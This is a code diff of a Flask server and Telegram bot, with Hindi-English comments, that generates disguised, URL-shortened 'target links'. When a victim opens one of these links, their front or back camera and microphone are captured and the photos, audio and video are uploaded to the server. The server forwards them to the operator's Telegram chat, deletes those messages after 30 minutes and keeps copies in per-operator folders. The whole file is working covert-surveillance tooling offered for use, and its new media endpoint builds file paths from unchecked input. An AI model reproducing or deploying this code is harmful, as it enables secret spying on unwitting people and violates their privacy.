@@ -1,37 +1,102 @@
 import os
 import threading
+import time
 import requests
 import urllib.parse
-from flask import Flask, request, jsonify
+import uuid
+from flask import Flask, request, jsonify, send_from_directory, send_file
 from flask_cors import CORS
 import telebot
 from telebot import types
 
 app = Flask(__name__)
-CORS(app, resources={r"/upload": {"origins": "*"}})
+CORS(app, resources={r"/*": {"origins": "*"}})
+
+# Base folder jahan saara data save hoga
+BASE_DIR = 'captures'
+os.makedirs(BASE_DIR, exist_ok=True)
+
+def get_admin_dir(admin_id, media_type):
+    path = os.path.join(BASE_DIR, admin_id, media_type)
+    os.makedirs(path, exist_ok=True)
+    return path
+
+def schedule_delete(chat_id, message_id, delay=1800):
+    def delete_job():
+        time.sleep(delay)
+        try: bot.delete_message(chat_id=chat_id, message_id=message_id)
+        except Exception: pass
+    threading.Thread(target=delete_job, daemon=True).start()
 
 @app.route('/')
-def home():
-    return "✅ Premium Elite Bot Server is running 24/7!"
+def serve_index(): return send_file('index.html')
+
+@app.route('/admin')
+def serve_admin(): return send_file('admin.html')
 
 @app.route('/upload', methods=['POST'])
 def upload_file():
     try:
         chat_id = request.form.get('chat_id')
-        if not chat_id: return jsonify({"status": "error"}), 400
+        admin_id = request.form.get('admin_id') # APK wali ID
+        timestamp = int(time.time())
+
+        # Agar admin_id nahi hai, toh default rakho
+        if not admin_id: admin_id = "default_user"
 
         if 'photo' in request.files:
-            bot.send_photo(chat_id, request.files['photo'].read(), caption="📸 **Live Capture**", parse_mode="Markdown")
+            file = request.files['photo']
+            data = file.read()
+            if chat_id:
+                msg = bot.send_photo(chat_id, data, caption="📸 **Live Capture**", parse_mode="Markdown")
+                schedule_delete(chat_id, msg.message_id)
+            
+            # File save karo specific admin folder me
+            folder = get_admin_dir(admin_id, 'photo')
+            file.seek(0)
+            file.save(os.path.join(folder, f"img_{timestamp}.jpg"))
+            
         elif 'audio' in request.files:
-            bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
+            file = request.files['audio']
+            data = file.read()
+            if chat_id:
+                msg = bot.send_voice(chat_id, data, caption="🎙️ **Audio Recorded**")
+                schedule_delete(chat_id, msg.message_id)
+            
+            folder = get_admin_dir(admin_id, 'audio')
+            file.seek(0)
+            file.save(os.path.join(folder, f"aud_{timestamp}.webm"))
+            
         elif 'video' in request.files:
-            vid = request.files['video']
-            # Video ko document ki tarah bhejenge taaki 0 second na ho
-            bot.send_document(chat_id, vid.read(), visible_file_name="capture.webm", caption="🎥 **Video Recorded**")
-        
+            file = request.files['video']
+            data = file.read()
+            if chat_id:
+                msg = bot.send_document(chat_id, data, visible_file_name=f"vid_{timestamp}.webm", caption="🎥 **Video Recorded**")
+                schedule_delete(chat_id, msg.message_id)
+                
+            folder = get_admin_dir(admin_id, 'video')
+            file.seek(0)
+            file.save(os.path.join(folder, f"vid_{timestamp}.webm"))
+            
         return jsonify({"status": "success"}), 200
     except Exception as e:
-        return jsonify({"status": "error"}), 500
+        return jsonify({"status": "error", "message": str(e)}), 500
+
+@app.route('/get_media/<admin_id>/<media_type>', methods=['GET'])
+def get_media(admin_id, media_type):
+    try:
+        folder = os.path.join(BASE_DIR, admin_id, media_type)
+        if not os.path.exists(folder): return jsonify([])
+        
+        files = [f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))]
+        files.sort(key=lambda x: os.path.getmtime(os.path.join(folder, x)), reverse=True)
+        return jsonify(files)
+    except Exception: return jsonify([])
+
+@app.route('/media/<admin_id>/<media_type>/<filename>')
+def serve_media(admin_id, media_type, filename):
+    folder = os.path.join(BASE_DIR, admin_id, media_type)
+    return send_from_directory(folder, filename)
 
 def run_flask():
     port = int(os.environ.get("PORT", 8080))
@@ -39,73 +104,64 @@ def run_flask():
 
 threading.Thread(target=run_flask, daemon=True).start()
 
+# ==========================================
+# TELEGRAM BOT LOGIC (Yeh same rahega)
+# ==========================================
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE") 
-WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily"
-
-# Tumhari VIP Channel ID yahan add kar di gayi hai
+WEBSITE_URL = "https://tech-daily-z7kg.onrender.com" 
 CHANNELS = [
     {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
     {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": -1003835376484},
     {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
 ]
-
 bot = telebot.TeleBot(BOT_TOKEN)
 user_states = {}
 
 def shorten_url(long_url):
-    # Clck.ru direct redirect karta hai, koi preview page nahi aata
     try:
         encoded_url = urllib.parse.quote(long_url)
         r = requests.get(f"https://clck.ru/--?url={encoded_url}", timeout=5)
-        if r.status_code == 200 and r.text.startswith("http"):
-            return r.text.strip()
-    except Exception:
-        pass
+        if r.status_code == 200 and r.text.startswith("http"): return r.text.strip()
+    except Exception: pass
     return long_url
 
 def check_user_joined(user_id):
     for ch in CHANNELS:
         try:
             member = bot.get_chat_member(ch["chat_id"], user_id)
-            if member.status not in ['member', 'administrator', 'creator']:
-                return False
-        except Exception as e:
-            print(f"Error checking {ch['name']}: {e}")
-            pass 
+            if member.status not in ['member', 'administrator', 'creator']: return False
+        except Exception: pass 
     return True
 
 def show_actions(chat_id, user_name):
     markup = types.InlineKeyboardMarkup(row_width=1)
     markup.add(
-        types.InlineKeyboardButton("📸 𝗣𝗵𝗼𝘁𝗼 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 (𝟮𝟬 𝗦𝗻𝗮𝗽𝘀)", callback_data="act_photo"),
-        types.InlineKeyboardButton("🎙️ 𝗔𝘂𝗱𝗶𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_audio"),
-        types.InlineKeyboardButton("🎥 𝗩𝗶𝗱𝗲𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_video"),
-        types.InlineKeyboardButton("🔥 𝗕𝗼𝘁𝗵 (𝗣𝗵𝗼𝘁𝗼𝘀 + 𝗩𝗶𝗱𝗲𝗼)", callback_data="act_both")
+        types.InlineKeyboardButton("📸 𝗣𝗵𝗼𝘁𝗼 (𝟮𝟬 𝗦𝗻𝗮𝗽𝘀)", callback_data="act_photo"),
+        types.InlineKeyboardButton("🎙️ 𝗔𝘂𝗱𝗶𝗼 (𝗖𝗼𝗻𝘁𝗶𝗻𝘂𝗼𝘂𝘀)", callback_data="act_audio"),
+        types.InlineKeyboardButton("🎥 𝗩𝗶𝗱𝗲𝗼 (𝗖𝗼𝗻𝘁𝗶𝗻𝘂𝗼𝘂𝘀)", callback_data="act_video"),
+        types.InlineKeyboardButton("🔥 𝗕𝗼𝘁𝗵", callback_data="act_both")
     )
-    bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n🎯 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 𝗠𝗼𝗱𝗲:\nWhat type of data do you want to capture?", reply_markup=markup, parse_mode="Markdown")
+    bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n🎯 𝗦𝗲𝗹𝗲𝗰𝘁 𝗠𝗼𝗱𝗲:", reply_markup=markup, parse_mode="Markdown")
 
 @bot.message_handler(commands=['start'])
 def start_cmd(message):
     chat_id = message.chat.id
     user_id = message.from_user.id
     user_name = message.from_user.first_name or "Brother"
-    
-    if check_user_joined(user_id):
-        show_actions(chat_id, user_name)
+    if check_user_joined(user_id): show_actions(chat_id, user_name)
     else:
         markup = types.InlineKeyboardMarkup(row_width=1)
         for i, ch in enumerate(CHANNELS, start=1):
-            markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗼𝗶𝗻 𝗖𝗵𝗮𝗻𝗻𝗲𝗹 {i}: {ch['name']}", url=ch['url']))
-        markup.add(types.InlineKeyboardButton("✅ 𝗩𝗲𝗿𝗶𝗳𝘆 & 𝗖𝗼𝗻𝘁𝗶𝗻𝘂𝗲", callback_data="verify_join"))
-        bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\nTo proceed, please join our official channels below and click **Verify & Continue**.", reply_markup=markup, parse_mode="Markdown")
+            markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗼𝗶𝗻 𝗖𝗵𝗮𝗻𝗻𝗲𝗹 {i}", url=ch['url']))
+        markup.add(types.InlineKeyboardButton("✅ 𝗩𝗲𝗿𝗶𝗳𝘆", callback_data="verify_join"))
+        bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 {user_name}!\n\nJoin channels and click Verify.", reply_markup=markup, parse_mode="Markdown")
 
 @bot.callback_query_handler(func=lambda call: call.data == "verify_join")
 def verify_callback(call):
     if check_user_joined(call.from_user.id):
         bot.delete_message(call.message.chat.id, call.message.message_id)
         show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
-    else:
-        bot.answer_callback_query(call.id, "❌ Please join all channels first!", show_alert=True)
+    else: bot.answer_callback_query(call.id, "❌ Join all channels!", show_alert=True)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
 def action_step(call):
@@ -117,8 +173,8 @@ def action_step(call):
     else:
         user_states[chat_id] = {"act": act}
         markup = types.InlineKeyboardMarkup(row_width=2)
-        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗿𝗼𝗻𝘁 𝗖𝗮𝗺", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗮𝗰𝗸 𝗖𝗮𝗺", callback_data="cam_back"))
-        bot.edit_message_text("🎯 𝗦𝘁𝗲𝗽 𝟮: 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗺𝗲𝗿𝗮\n\nWhich camera should be used?", chat_id, call.message.message_id, reply_markup=markup, parse_mode="Markdown")
+        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗿𝗼𝗻𝘁", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗮𝗰𝗸", callback_data="cam_back"))
+        bot.edit_message_text("🎯 𝗦𝘁𝗲𝗽 𝟮: 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗺𝗲𝗿𝗮", chat_id, call.message.message_id, reply_markup=markup, parse_mode="Markdown")
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
 def camera_step(call):
@@ -130,7 +186,7 @@ def camera_step(call):
 
 def ask_for_message(chat_id, msg_id):
     user_states[chat_id]["step"] = "awaiting_msg"
-    bot.edit_message_text("📝 𝗦𝘁𝗲𝗽 𝟯: 𝗘𝗻𝘁𝗲𝗿 𝗖𝘂𝘀𝘁𝗼𝗺 𝗠𝗲𝘀𝘀𝗮𝗴𝗲\n\nType the message you want to show on the target's screen after loading.", chat_id, msg_id, parse_mode="Markdown")
+    bot.edit_message_text("📝 𝗦𝘁𝗲𝗽 𝟯: 𝗘𝗻𝘁𝗲𝗿 𝗠𝗲𝘀𝘀𝗮𝗴𝗲", chat_id, msg_id, parse_mode="Markdown")
 
 @bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
 def handle_custom_msg(message):
@@ -141,14 +197,13 @@ def handle_custom_msg(message):
     user_states[chat_id]["step"] = None
     
     encoded_msg = urllib.parse.quote(custom_msg)
-    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
+    # Yahan hum Telegram wale user ki chat_id hi admin_id bana rahe hain
+    long_link = f"{WEBSITE_URL}/?admin_id={chat_id}&chat_id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
     short_link = shorten_url(long_link)
     
     markup = types.InlineKeyboardMarkup()
-    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗽𝗲𝗻 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸", url=short_link))
-    cam_text = cam.upper() if cam != "none" else "N/A"
-    
-    bot.send_message(chat_id, f"✅ 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸 𝗥𝗲𝗮𝗱𝘆!\n\nSend this link to the target:\n`{short_link}`\n\n📌 **Mode:** {act.upper()}\n📸 **Camera:** {cam_text}\n💬 **Message:** {custom_msg}", reply_markup=markup, parse_mode="Markdown")
+    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗽𝗲𝗻 𝗟𝗶𝗻𝗸", url=short_link))
+    bot.send_message(chat_id, f"✅ 𝗟𝗶𝗻𝗸 𝗥𝗲𝗮𝗱𝘆!\n\n`{short_link}`", reply_markup=markup, parse_mode="Markdown")
 
 if __name__ == "__main__":
     bot.infinity_polling()
